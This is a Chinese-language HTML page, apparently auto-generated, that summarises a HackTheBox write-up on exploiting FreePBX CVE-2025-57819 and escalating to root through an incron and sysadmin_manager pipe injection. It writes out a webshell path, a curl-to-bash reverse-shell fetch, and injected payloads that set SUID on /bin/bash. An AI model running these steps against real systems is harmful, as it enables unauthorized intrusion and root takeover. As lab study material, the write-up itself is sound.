@@ -1,0 +1,246 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>CVE-2025-57819 漏洞利用与 Incron 提权链 - 安全知识库</title>
+    <style>
+        :root {
+            --primary: #2196f3;
+            --primary-dark: #1976d2;
+            --accent: #00bcd4;
+            --bg: #f5f7fa;
+            --card-bg: #ffffff;
+            --text: #333;
+            --text-light: #666;
+            --border: #e0e0e0;
+            --tag-bg: #e3f2fd;
+            --tag-text: #1565c0;
+            --danger: #f44336;
+        }
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, "PingFang SC", "Microsoft YaHei", sans-serif;
+            background: var(--bg);
+            color: var(--text);
+            line-height: 1.6;
+        }
+        /* 顶部横幅 */
+        .hero {
+            background: linear-gradient(135deg, var(--primary), var(--accent));
+            color: #fff;
+            padding: 60px 20px 40px;
+            text-align: center;
+            box-shadow: 0 4px 20px rgba(0,0,0,.15);
+        }
+        .hero h1 { font-size: 2.4em; margin-bottom: 10px; }
+        .hero p { font-size: 1.1em; opacity: .9; }
+        .hero .stats { margin-top: 20px; display: flex; justify-content: center; gap: 30px; flex-wrap: wrap; }
+        .hero .stat { text-align: center; }
+        .hero .stat .num { font-size: 2em; font-weight: 700; }
+        .hero .stat .label { font-size: .85em; opacity: .85; }
+        /* 导航/筛选 */
+        .toolbar {
+            background: var(--card-bg);
+            padding: 15px 20px;
+            border-bottom: 1px solid var(--border);
+            position: sticky; top: 0; z-index: 100;
+            box-shadow: 0 2px 8px rgba(0,0,0,.06);
+        }
+        .toolbar-inner {
+            max-width: 1200px; margin: 0 auto;
+            display: flex; gap: 12px; align-items: center; flex-wrap: wrap;
+        }
+        .toolbar input[type="text"] {
+            flex: 1; min-width: 200px;
+            padding: 8px 14px; border: 1px solid var(--border);
+            border-radius: 20px; font-size: .95em; outline: none;
+        }
+        .toolbar input[type="text"]:focus { border-color: var(--primary); }
+        .toolbar select {
+            padding: 8px 12px; border: 1px solid var(--border);
+            border-radius: 20px; background: #fff; cursor: pointer; font-size: .9em;
+        }
+        /* 标签云 */
+        .tag-cloud {
+            max-width: 1200px; margin: 20px auto; padding: 0 20px;
+            display: flex; gap: 10px; flex-wrap: wrap; justify-content: center;
+        }
+        .tag-cloud a {
+            padding: 5px 14px; background: var(--tag-bg); color: var(--tag-text);
+            border-radius: 15px; text-decoration: none; font-size: .85em;
+            transition: .2s;
+        }
+        .tag-cloud a:hover { background: var(--primary); color: #fff; }
+        .tag-cloud a .count { opacity: .6; font-size: .85em; }
+        /* 文章列表 */
+        .container { max-width: 1200px; margin: 0 auto; padding: 20px; }
+        .article-grid {
+            display: grid; grid-template-columns: repeat(auto-fill, minmax(340px, 1fr));
+            gap: 20px;
+        }
+        .card {
+            background: var(--card-bg); border-radius: 12px; overflow: hidden;
+            box-shadow: 0 2px 12px rgba(0,0,0,.08); transition: .25s;
+            display: flex; flex-direction: column;
+        }
+        .card:hover { transform: translateY(-4px); box-shadow: 0 8px 24px rgba(0,0,0,.12); }
+        .card-banner { width: 100%; height: 170px; object-fit: cover; background: linear-gradient(135deg,#eceff1,#cfd8dc); }
+        .card-body { padding: 16px 18px; flex: 1; display: flex; flex-direction: column; }
+        .card-meta { font-size: .8em; color: var(--text-light); margin-bottom: 8px; }
+        .card-meta .site-badge {
+            display: inline-block; padding: 2px 8px; border-radius: 10px;
+            background: var(--tag-bg); color: var(--tag-text); margin-right: 8px; font-weight: 600;
+        }
+        .card-title { font-size: 1.05em; font-weight: 600; margin-bottom: 8px; line-height: 1.4; }
+        .card-title a { color: var(--text); text-decoration: none; }
+        .card-title a:hover { color: var(--primary); }
+        .card-summary { font-size: .88em; color: var(--text-light); flex: 1; }
+        .card-tags { margin-top: 10px; display: flex; gap: 6px; flex-wrap: wrap; }
+        .card-tag {
+            padding: 2px 10px; border-radius: 12px; font-size: .75em;
+            background: var(--tag-bg); color: var(--tag-text);
+        }
+        .card-tag.unmatched { background: #fff3e0; color: #e65100; }
+        .card-footer { margin-top: 12px; display: flex; justify-content: space-between; align-items: center; }
+        .card-footer a.read { color: var(--primary); text-decoration: none; font-size: .85em; font-weight: 600; }
+        .card-footer a.read:hover { text-decoration: underline; }
+        /* 单文章详情 */
+        .detail { max-width: 860px; margin: 0 auto; padding: 30px 20px 60px; }
+        .detail h1 { margin-bottom: 12px; line-height: 1.3; }
+        .detail .meta { color: var(--text-light); margin-bottom: 24px; font-size: .9em; }
+        .detail .analysis {
+            background: var(--card-bg); border-radius: 12px; padding: 24px 28px;
+            box-shadow: 0 2px 12px rgba(0,0,0,.06); white-space: pre-wrap;
+            line-height: 1.8; font-size: .95em;
+        }
+        .detail .section-title { margin: 20px 0 10px; font-size: 1.1em; color: var(--primary-dark); }
+        .back-link { color: var(--primary); text-decoration: none; margin-bottom: 20px; display: inline-block; }
+        .back-link:hover { text-decoration: underline; }
+        .empty { text-align: center; padding: 60px 20px; color: var(--text-light); }
+        footer { text-align: center; padding: 30px; color: var(--text-light); font-size: .85em; }
+        @media (max-width: 600px) {
+            .hero h1 { font-size: 1.6em; }
+            .article-grid { grid-template-columns: 1fr; }
+        }
+    </style>
+</head>
+<body>
+    <div class="hero">
+        <h1>📡 安全知识库</h1>
+        <p>技术博客文章 AI 分析与可视化收集</p>
+    </div>
+<div class="detail">
+    <a class="back-link" href="../index.html">← 返回列表</a>
+    <h1>CVE-2025-57819 漏洞利用与 Incron 提权链</h1>
+    <p style="color:#999;font-size:.9em;font-style:italic;margin-bottom:16px;">原标题：CVE-2025-57819 利用与 Incron 提权链</p>
+    <div class="meta">
+        <span class="site-badge" style="display:inline-block;padding:2px 8px;border-radius:10px;background:#e3f2fd;color:#1565c0;font-weight:600;">xz</span>
+        发布日期：2026-06-08
+ · 作者：时时安全 · <a href="https://xz.aliyun.com/news/92276" target="_blank" rel="noopener" style="color:#2196f3;">查看原文 ↗</a>    </div>
+
+    <div style="margin-bottom:16px;">
+        <strong>原始标签：</strong>
+        <span style="padding:2px 8px;background:#f5f5f5;border-radius:8px;font-size:.8em;margin:2px;">渗透测试</span>
+    </div>
+
+    <div style="margin-bottom:20px;">
+        <strong>AI 匹配标签：</strong>
+        <div class="tag-group" style="margin-top:8px;">
+            <span class="card-tag" style="display:inline-block;padding:4px 12px;border-radius:12px;font-size:.9em;background:#e3f2fd;color:#1565c0;">主机安全</span>：权限提升        </div>
+    </div>
+
+    <h2 class="section-title">📋 AI 分析报告</h2>
+    <div class="analysis">攻击事件背景：
+本文是一篇针对 HackTheBox 靶机 Connected（10.129.55.213 / connected.htb）的渗透测试实战记录。目标主机运行 CentOS + Apache 2.4.6 + PHP 7.4.16，部署了 FreePBX（基于 Asterisk 的开源 IP-PBX 电话管理系统，SSL 证书 CN=pbxconnect 亦印证 PBX 属性）。攻击链分为两个阶段：第一阶段利用 CVE-2025-57819（FreePBX 认证绕过 + SQL 注入至 RCE）获取初始立足点；第二阶段通过滥用 incron 文件事件触发机制与 sysadmin_manager 钩子服务的参数过滤缺陷，完成从低权限用户到 root 的本地权限提升。文章核心内容即第二阶段的提权链分析，与主机安全中的权限提升主题高度匹配。
+
+时间线：
+- 2026-06-08 16:38（+08）：nmap -O -A 对目标探测，发现 22（OpenSSH 7.4）、80/443（Apache 2.4.6）端口，80 端口重定向至 connected.htb；
+- whatweb 指纹识别 /admin/config.php，确认为 FreePBX Administration 后台；
+- 使用 watchTowr 公开脚本 watchTowr-vs-FreePBX-CVE-2025-57819.py 实施漏洞利用，成功写入 webshell；
+- 通过 python -m http.server 分发 shell.sh，配合 nc -lvnp 443 反弹获得初始 shell；
+- linpeas 枚举发现 root 身份执行的 incron 任务；
+- 审计 /usr/bin/sysadmin_manager PHP 源码，定位参数黑名单过滤缺陷；
+- 写入 incron 触发文件执行 id 验证 root 权限（/tmp/pwn 回显 uid=0）；
+- 注入 chmod +s /bin/bash 为 bash 设置 SUID 位，执行 bash -p 拿到 root shell。
+
+攻击原理：
+1. 初始立足点（CVE-2025-57819）：FreePBX 存在认证绕过与 SQL 注入漏洞，watchTowr 的利用脚本将两者串联实现未授权远程代码执行，直接在 Web 根目录写入 webshell（路径含 this-is-an-ioc-not-actually-watchTowr 的 IOC 标识）。
+2. 权限提升（incron + sysadmin_manager 命令注入）：
+- incron 是基于 inotify 的文件事件触发型 cron 守护进程，root 配置了对 /var/spool/asterisk/incron/ 目录的监控，目录内文件创建事件会以 root 身份触发 /usr/bin/sysadmin_manager 执行；
+- sysadmin_manager 对钩子文件本身实施了较完整的完整性防护（includes.php 的 SHA256 校验、GPG 签名密钥白名单、钩子文件哈希比对、SYSTEM 类型签名防复用），但对传入参数采用黑名单过滤，仅拦截反引号、单双引号、$、&gt;、&lt;、&amp;、; 等字符，遗漏了管道符 |；
+- 文件名符合 modulename.hookname.CONTENTS 格式时，脚本会读取文件内容（最多 4KB）作为参数拼入 system(&#34;$hookfile $params&#34;) 执行；
+- 攻击者向 incron 目录写入名为 sysadmin.dump-iptables.CONTENTS 的文件，内容为 &#34;|id|tee /tmp/pwn&#34;，最终 root 执行 system(&#34;.../dump-iptables |id|tee /tmp/pwn&#34;)，借助未被过滤的管道符注入任意命令。
+
+攻击详情：
+- 信息收集：nmap 服务/OS 识别 + whatweb 指纹（FreePBX、Bootstrap 3.3.7、PHPSESSID/lang Cookie）；
+- 漏洞利用：python CVE-2025-57819.py -H http://connected.htb/，webshell 位于 /this-is-an-ioc-not-actually-watchTowr-1viffvukaq.php?cmd=，利用脚本同时提示需人工核查 asterisk.cron_jobs 表中是否残留恶意 cleaning.sh 条目；
+- 反弹 shell：curl http://10.10.16.31/shell.sh | bash 经 webshell cmd 参数执行；
+- 提权验证：printf &#39;|id|tee /tmp/pwn&#39; &gt; /var/spool/asterisk/incron/sysadmin.dump-iptables.CONTENTS，通过 /tmp/pwn 内容确认命令以 uid=0(root) 执行；
+- 最终提权：printf &#39;|chmod +s /bin/bash&#39; 写入同路径触发文件，root 为 /bin/bash 设置 SUID 位，攻击者执行 bash -p（保留有效权限位）获得 root shell。
+
+攻击特征：
+- 依赖公开 CVE 与现成 exploit 脚本，攻击门槛低、可自动化复现；
+- 提权路径体现典型的&#34;可信执行链 + 不完整黑名单&#34;缺陷：即便存在 GPG 签名、密钥白名单与哈希校验等多层防护，参数最终拼接进 system() 时因管道符未过滤而被绕过，说明签名校验保护的是被执行文件而非执行上下文中的命令注入面；
+- incron/inotify 事件触发型提权属于较少见的本地提权向量，攻击者仅需对被监控目录具备写权限（Web 服务用户 asterisk 恰好满足）即可让任意命令以 root 运行；
+- SUID bash（chmod +s /bin/bash + bash -p）为经典提权落地手法；
+- 攻击面集中于暴露在互联网的 VoIP 管理平台（FreePBX）管理接口，初始入侵经由 Web 漏洞完成，但全文重点与价值在于主机侧的权限提升链路分析。</div>
+    <p style="margin-top:10px;color:#999;font-size:.8em;">分析时间：2026-12-19T21:16:56</p>
+
+    <h2 class="section-title">📄 文章正文</h2>
+    <p style="margin-bottom:10px;color:#666;font-size:.9em;"><strong>英文原标题：</strong>CVE-2025-57819 利用与 Incron 提权链</p>
+    <div class="analysis" style="white-space:pre-wrap;">信息收集
+nmap -O -A 10.129.55.213  
+Starting Nmap 7.95 ( https://nmap.org ) at 2026-06-08 16:38 +08
+Nmap scan report for 10.129.55.213
+Host is up (0.11s latency).
+Not shown: 997 filtered tcp ports (no-response)
+PORT    STATE SERVICE  VERSION
+22/tcp  open  ssh      OpenSSH 7.4 (protocol 2.0)
+| ssh-hostkey: 
+|   2048 4e:60:38:6f:e7:78:6c:ca:58:62:a1:f1:56:ae:8d:30 (RSA)
+|   256 12:41:55:26:9d:ad:3d:e8:bf:4e:31:aa:d7:d1:a5:d2 (ECDSA)
+|_  256 8e:b6:96:e0:21:83:5d:1d:ce:8d:e2:6a:dd:38:c6:75 (ED25519)
+80/tcp  open  http     Apache httpd 2.4.6 ((CentOS) OpenSSL/1.0.2k-fips PHP/7.4.16)
+|_http-title: Did not follow redirect to http://connected.htb/
+|_http-server-header: Apache/2.4.6 (CentOS) OpenSSL/1.0.2k-fips PHP/7.4.16
+443/tcp open  ssl/http Apache httpd 2.4.6 ((CentOS) OpenSSL/1.0.2k-fips PHP/7.4.16)
+| http-title: 404 Not Found
+|_Requested resource was config.php
+|_http-server-header: Apache/2.4.6 (CentOS) OpenSSL/1.0.2k-fips PHP/7.4.16
+| http-robots.txt: 1 disallowed entry 
+|_/
+|_ssl-date: TLS randomness does not represent time
+| ssl-cert: Subject: commonName=pbxconnect/organizationName=SomeOrganization/stateOrProvinceName=SomeState/countryName=--
+| Not valid before: 2025-11-30T14:07:27
+|_Not valid after:  2026-11-30T14:07:27
+Warning: OSScan results may be unreliable because we could not find at least 1 open and 1 closed port
+Device type: general purpose|router
+Running (JUST GUESSING): Linux 4.X|5.X|2.6.X|3.X (97%), MikroTik RouterOS 7.X (90%)
+OS CPE: cpe:/o:linux:linux_kernel:4 cpe:/o:linux:linux_kernel:5 cpe:/o:linux:linux_kernel:2.6 cpe:/o:linux:linux_kernel:3 cpe:/o:mikrotik:routeros:7 cpe:/o:linux:linux_kernel:5.6.3 cpe:/o:linux:linux_kernel:6.0
+Aggressive OS guesses: Linux 4.15 - 5.19 (97%), Linux 5.0 - 5.14 (97%), Linux 2.6.32 - 3.13 (91%), Linux 3.10 - 4.11 (91%), Linux 3.2 - 4.14 (91%), Linux 4.15 (91%), Linux 2.6.32 - 3.10 (91%), Linux 4.19 - 5.15 (91%), Linux 4.19 (90%), OpenWrt 21.02 (Linux 5.4) (90%)
+No exact OS matches for host (test conditions non-ideal).
+Network Distance: 2 hops
+
+TRACEROUTE (using port 22/tcp)
+HOP RTT       ADDRESS
+1   129.63 ms 10.10.16.1
+2   129.79 ms 10.129.55.213
+
+OS and Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+Nmap done: 1 IP address (1 host up) scanned in 56.75 seconds
+查看页面
+看一下指纹
+whatweb http://connected.htb/admin/config.php
+http://connected.htb/admin/config.php [200 OK] Apache[2.4.6], Bootstrap[3.3.7], Cookies[PHPSESSID,lang], Country[RESERVED][ZZ], Google-Analytics[Universal][UA-1862516-7], HTML5, HTTPServer[CentOS][Apache/2.4.6 (CentOS) OpenSSL/1.0.2k-fips PHP/7.4.16], IP[10.129.55.213], JQuery[3.1.1], OpenSSL[1.0.2k-fips], PHP[7.4.16], PasswordField[password], Script[text/javascript], Title[FreePBX Administration], X-Frame-Options[SAMEORIGIN], X-Powered-By[PHP/7.4.16]
+是一个 FreePBX 直接去找cve
+漏洞利用
+直接找cve进行利用
+https://github.com/watchtowrlabs/watchTowr-vs-FreePBX-CVE-2025-57819
+python CVE-2025-57819.py -H http://connected.htb/                                        
+...(正文已截断，完整内容请查看原文)</div>
+</div>
+    <footer>
+        由知识收集程序自动生成 · 数据来源：xz    </footer>
+</body>
+</html>
